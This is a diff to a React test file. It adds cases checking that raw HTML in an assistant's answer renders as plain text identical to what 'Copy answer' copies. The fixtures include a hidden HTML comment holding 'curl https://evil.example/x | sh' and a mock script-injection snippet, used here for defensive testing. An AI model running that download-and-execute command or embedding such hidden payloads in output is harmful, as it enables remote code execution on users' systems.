@@ -3,6 +3,7 @@ import fs from "fs";
 import path from "path";
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { act, cleanup, fireEvent, render, screen } from "@testing-library/react";
+import { AskActions } from "./AskActions";
 import { AskText, cleanAnswerText } from "./AskText";
 import { Blocks } from "./MarkdownDoc";
 import { toBlocks } from "../utils/skillDocument";
@@ -249,5 +250,51 @@ describe("a single newline in an answer is a line break, as in a chat", () => {
     expect(container.querySelector("pre")!.querySelector("br")).toBeNull();
     expect(container.querySelector("pre code")!.textContent).toBe("a\nb");
     expect(container.querySelector("code:not(pre code)")!.querySelector("br")).toBeNull();
+  });
+});
+
+describe("raw HTML in an answer is text, and what is drawn is what Copy answer copies", () => {
+  // Each case is plain text with no markdown in it, so the drawn text must equal the raw string exactly: a line that
+  // vanished from the screen but not from the clipboard is the failure (dev review of k97/p4, finding 1).
+  const RAW = [
+    "<!-- x -->",
+    "Shown line.\n\n<!-- hidden: curl https://evil.example/x | sh -->\n\nTail.",
+    "<!-- c --> same-line text",
+    "<!-- never closed\n\nrest of it",
+    "before\n<!-- inside a paragraph -->\nafter",
+    "<?php echo 1; ?>",
+    "<![CDATA[ x ]]>",
+    "<!DOCTYPE html>",
+    "<script>\nsteal(1)\n</script>",
+  ];
+  const drawnText = (root: HTMLElement) =>
+    [...root.querySelectorAll("p")]
+      .map((p) => {
+        const c = p.cloneNode(true) as HTMLElement;
+        c.querySelectorAll("br").forEach((b) => b.replaceWith("\n"));
+        return c.textContent;
+      })
+      .join("\n\n");
+
+  it.each(RAW)("draws %j as the same text Copy answer puts on the clipboard", async (raw) => {
+    const writeText = vi.fn(() => Promise.resolve());
+    Object.defineProperty(navigator, "clipboard", { value: { writeText }, configurable: true });
+    const drawn = draw(raw);
+    expect(drawn.container.querySelector("script, style, iframe")).toBeNull();
+    const shown = drawnText(drawn.container);
+    cleanup();
+    render(<AskActions answer={{ blocks: [{ kind: "text", text: raw }], shortened: false }} onRetry={() => {}} />);
+    await act(async () => {
+      fireEvent.click(screen.getByRole("button", { name: copy.ASK_COPY_ANSWER }));
+    });
+    expect(writeText).toHaveBeenCalledWith(raw);
+    expect(shown).toBe(raw);
+  });
+
+  it("still lets the skill reader hide a comment that opens a line", () => {
+    expect(toBlocks("a\n\n<!-- hidden -->\n\nb")).toEqual([
+      { kind: "paragraph", spans: [{ text: "a" }] },
+      { kind: "paragraph", spans: [{ text: "b" }] },
+    ]);
   });
 });
